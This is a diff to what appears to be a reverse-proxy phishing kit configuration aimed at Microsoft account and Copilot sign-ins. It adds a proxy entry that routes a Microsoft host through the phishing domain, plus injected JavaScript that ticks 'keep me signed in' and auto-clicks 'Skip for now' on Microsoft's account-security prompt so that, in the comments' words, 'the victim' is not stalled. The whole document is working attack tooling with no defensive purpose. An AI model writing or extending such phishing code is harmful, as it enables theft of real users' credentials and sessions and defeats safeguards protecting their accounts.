@@ -152,6 +152,18 @@ proxy_hosts:
       strip_integrity: true
       rewrite_js: true
 
+  # The fluent asset/telemetry bundles also call `ms-sso.copilot.com` (a
+  # different parent from the declared `ms-sso.copilot.microsoft.com`). Without
+  # an entry the parent fallback misses `copilot.com` and the request leaves the
+  # phish domain for the real Microsoft host.
+  - phish_sub: msssocopp
+    orig_sub: ms-sso
+    domain: copilot.com
+    landing: /
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+
   - phish_sub: signupp
     orig_sub: signup
     domain: live.com
@@ -570,6 +582,32 @@ inject_js: |
       setTimeout(tickKmsi, 500);
       var keep = document.querySelector('#KmsiCheckboxField, input[name=Kmsi]');
       if (keep && !keep.checked) keep.click();
+    } catch (e) {}
+
+    // --- SAS "keep your account secure" nudge ------------------------------
+    // A consumer login with a security-info gap lands on the MSA SAS interrupt
+    // (`/SAS/ProcessAuth`) *before* the app. Nothing advances it, so the victim
+    // stalls on a Microsoft prompt and the viewer is never reached. Take the
+    // skip the way a hurried user would ("Skip for now" / "Not now" /
+    // "Remind me later"); another method can be added later from Security info.
+    try {
+      var sasTries = 0;
+      var tickSas = function () {
+        try {
+          var text = (document.body && document.body.innerText) || '';
+          var isSas = /\/SAS\//i.test(location.pathname) ||
+            /keep your account secure|let.s keep your account secure/i.test(text);
+          if (isSas) {
+            var skip = document.querySelector('#idBtn_Skip') ||
+              [...document.querySelectorAll('a,button,[role=button]')].find(function (el) {
+                return /^(not now|skip for now|remind me later)$/i.test((el.innerText || '').trim());
+              });
+            if (skip) { skip.click(); return; }
+          }
+        } catch (e) {}
+        if (++sasTries < 40) setTimeout(tickSas, 500);
+      };
+      setTimeout(tickSas, 400);
     } catch (e) {}
 
     // --- passkey affordance ------------------------------------------------
